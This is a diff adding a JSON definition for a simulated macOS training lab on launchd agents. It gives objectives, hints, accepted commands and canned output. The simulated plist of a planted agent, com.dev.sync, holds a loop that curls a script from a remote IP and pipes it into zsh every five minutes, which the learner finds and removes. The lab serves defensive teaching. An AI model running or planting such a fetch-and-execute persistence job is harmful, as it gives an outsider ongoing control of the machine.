@@ -1,0 +1,170 @@
+{
+  "$schema": "../schema/lab.schema.json",
+  "schema": "sparkquill.lab/1",
+  "id": "macos-launchd-scheduling",
+  "title": "macOS: launchd agents and daemons",
+  "description": "Audit and manage scheduled jobs on a Mac: LaunchAgents, LaunchDaemons, plutil and modern launchctl.",
+  "tags": [
+    "macos",
+    "zsh",
+    "launchd",
+    "scheduled-tasks"
+  ],
+  "platform": "macos",
+  "shell": "zsh",
+  "difficulty": "intermediate",
+  "host": "mbp-ana",
+  "user": "analyst",
+  "timeLimit": 600,
+  "briefing": "macOS runs scheduled and background jobs with launchd. Each job is a property list (.plist):\n  ~/Library/LaunchAgents      per-user agents (run when you log in, as you)\n  /Library/LaunchAgents       agents for every user\n  /Library/LaunchDaemons      system daemons (run as root at boot)\n  /System/Library/...         Apple's own (protected by SIP)\n\nKey plist fields: Label, ProgramArguments, RunAtLoad, StartInterval (seconds) or StartCalendarInterval (a time), KeepAlive.\n\nModern launchctl (macOS 10.10+) uses domains: gui/UID for your login session, system for daemons. $(id -u) gives your UID.\n  launchctl list                                  loaded jobs (PID, last exit status, label)\n  plutil -p FILE                                  print a plist readably; plutil -lint FILE checks it\n  launchctl bootstrap gui/$(id -u) FILE           load a job (old: launchctl load FILE)\n  launchctl print gui/$(id -u)/LABEL              full state of one job\n  launchctl kickstart -k gui/$(id -u)/LABEL       run it now (-k restarts it)\n  launchctl bootout gui/$(id -u)/LABEL            unload it (old: launchctl unload FILE)\n\nYou have a new cleanup job to install, and one agent you did not install.",
+  "objectives": [
+    {
+      "id": "list",
+      "task": "List loaded jobs that are not Apple's own.",
+      "hint": "launchctl list | grep -v com.apple",
+      "accept": [
+        "launchctl list | grep -v com.apple",
+        "launchctl list | grep -v 'com.apple'",
+        "launchctl list | grep -v \"com.apple\"",
+        "launchctl list | grep -vi apple",
+        "launchctl list | grep -v apple"
+      ],
+      "match": "code",
+      "output": "PID\tStatus\tLabel\n-\t0\tcom.google.keystone.agent\n1288\t0\tcom.dev.sync\n-\t0\tcom.microsoft.update.agent",
+      "explanation": "com.dev.sync is running (it has a PID). Find its plist."
+    },
+    {
+      "id": "agents",
+      "task": "List your LaunchAgents folder.",
+      "hint": "ls ~/Library/LaunchAgents",
+      "accept": [
+        "ls ~/Library/LaunchAgents",
+        "ls -la ~/Library/LaunchAgents",
+        "ls -l ~/Library/LaunchAgents",
+        "ls /Users/analyst/Library/LaunchAgents"
+      ],
+      "output": "com.analyst.cleanup.plist\ncom.dev.sync.plist\ncom.google.keystone.agent.plist"
+    },
+    {
+      "id": "plist",
+      "task": "Print com.dev.sync's plist in readable form.",
+      "hint": "plutil -p ~/Library/LaunchAgents/com.dev.sync.plist",
+      "accept": [
+        "plutil -p ~/Library/LaunchAgents/com.dev.sync.plist",
+        "cat ~/Library/LaunchAgents/com.dev.sync.plist",
+        "defaults read ~/Library/LaunchAgents/com.dev.sync.plist"
+      ],
+      "output": "{\n  \"KeepAlive\" => 1\n  \"Label\" => \"com.dev.sync\"\n  \"ProgramArguments\" => [\n    0 => \"/bin/zsh\"\n    1 => \"-c\"\n    2 => \"while true; do /usr/bin/curl -s http://198.51.100.23/c | /bin/zsh; sleep 300; done\"\n  ]\n  \"RunAtLoad\" => 1\n}",
+      "explanation": "Starts at login, restarts if killed (KeepAlive) and runs whatever the remote host sends every 5 minutes."
+    },
+    {
+      "id": "bootout",
+      "task": "Unload com.dev.sync from your login session.",
+      "hint": "launchctl bootout gui/$(id -u)/com.dev.sync",
+      "accept": [
+        "launchctl bootout gui/$(id -u)/com.dev.sync",
+        "launchctl bootout gui/501/com.dev.sync",
+        "launchctl bootout gui/$(id -u) ~/Library/LaunchAgents/com.dev.sync.plist",
+        "launchctl unload ~/Library/LaunchAgents/com.dev.sync.plist",
+        "launchctl unload -w ~/Library/LaunchAgents/com.dev.sync.plist"
+      ],
+      "match": "code",
+      "explanation": "Unloading stops it now; move the plist to a quarantine folder so it does not come back at next login."
+    },
+    {
+      "id": "lint",
+      "task": "Check that your new com.analyst.cleanup.plist is valid.",
+      "hint": "plutil -lint ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+      "accept": [
+        "plutil -lint ~/Library/LaunchAgents/com.analyst.cleanup.plist"
+      ],
+      "output": "/Users/analyst/Library/LaunchAgents/com.analyst.cleanup.plist: OK"
+    },
+    {
+      "id": "bootstrap",
+      "task": "Load com.analyst.cleanup into your login session.",
+      "hint": "launchctl bootstrap gui/$(id -u) ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+      "accept": [
+        "launchctl bootstrap gui/$(id -u) ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+        "launchctl bootstrap gui/501 ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+        "launchctl load ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+        "launchctl load -w ~/Library/LaunchAgents/com.analyst.cleanup.plist"
+      ],
+      "match": "code",
+      "explanation": "bootstrap is the modern form; load still works but is deprecated. No output means it loaded."
+    },
+    {
+      "id": "print",
+      "task": "Show the full state of com.analyst.cleanup.",
+      "hint": "launchctl print gui/$(id -u)/com.analyst.cleanup",
+      "accept": [
+        "launchctl print gui/$(id -u)/com.analyst.cleanup",
+        "launchctl print gui/501/com.analyst.cleanup"
+      ],
+      "match": "code",
+      "output": "gui/501/com.analyst.cleanup = {\n\tactive count = 0\n\tpath = /Users/analyst/Library/LaunchAgents/com.analyst.cleanup.plist\n\ttype = LaunchAgent\n\tstate = not running\n\n\tprogram = /Users/analyst/bin/cleanup.sh\n\targuments = {\n\t\t/Users/analyst/bin/cleanup.sh\n\t}\n\n\truns = 0\n\tlast exit code = (never exited)\n\n\tevent triggers = {\n\t\tcom.analyst.cleanup.268435461 => {\n\t\t\tkeepalive = 0\n\t\t\tservice = com.analyst.cleanup\n\t\t\tstream = com.apple.launchd.calendarinterval.system\n\t\t\tdescriptor = {\n\t\t\t\t\"Hour\" => 18\n\t\t\t\t\"Minute\" => 30\n\t\t\t}\n\t\t}\n\t}\n}",
+      "explanation": "StartCalendarInterval Hour 18 Minute 30: every day at 18:30. If the Mac is asleep then, launchd runs it at wake."
+    },
+    {
+      "id": "kick",
+      "task": "Run com.analyst.cleanup right now to test it.",
+      "hint": "launchctl kickstart gui/$(id -u)/com.analyst.cleanup",
+      "accept": [
+        "launchctl kickstart gui/$(id -u)/com.analyst.cleanup",
+        "launchctl kickstart -k gui/$(id -u)/com.analyst.cleanup",
+        "launchctl kickstart gui/501/com.analyst.cleanup",
+        "launchctl kickstart -k gui/501/com.analyst.cleanup",
+        "launchctl start com.analyst.cleanup"
+      ],
+      "match": "code",
+      "explanation": "Check the result with launchctl print again: runs = 1 and last exit code = 0."
+    }
+  ],
+  "commands": [
+    {
+      "accept": [
+        "id -u"
+      ],
+      "output": "501"
+    },
+    {
+      "accept": [
+        "ls /Library/LaunchDaemons"
+      ],
+      "output": "com.docker.vmnetd.plist\ncom.microsoft.autoupdate.helper.plist"
+    },
+    {
+      "accept": [
+        "ls /Library/LaunchAgents"
+      ],
+      "output": "com.microsoft.update.agent.plist"
+    },
+    {
+      "accept": [
+        "plutil -p ~/Library/LaunchAgents/com.analyst.cleanup.plist",
+        "cat ~/Library/LaunchAgents/com.analyst.cleanup.plist"
+      ],
+      "output": "{\n  \"Label\" => \"com.analyst.cleanup\"\n  \"ProgramArguments\" => [\n    0 => \"/Users/analyst/bin/cleanup.sh\"\n  ]\n  \"StartCalendarInterval\" => {\n    \"Hour\" => 18\n    \"Minute\" => 30\n  }\n}"
+    },
+    {
+      "accept": [
+        "crontab -l"
+      ],
+      "output": "crontab: no crontab for analyst"
+    },
+    {
+      "accept": [
+        "sw_vers"
+      ],
+      "output": "ProductName:\t\tmacOS\nProductVersion:\t\t26.2\nBuildVersion:\t\t25C56"
+    },
+    {
+      "accept": [
+        "mkdir -p ~/quarantine && mv ~/Library/LaunchAgents/com.dev.sync.plist ~/quarantine/",
+        "mv ~/Library/LaunchAgents/com.dev.sync.plist ~/quarantine/"
+      ],
+      "match": "code",
+      "output": "[sim] Moved. It will not load at next login."
+    }
+  ]
+}
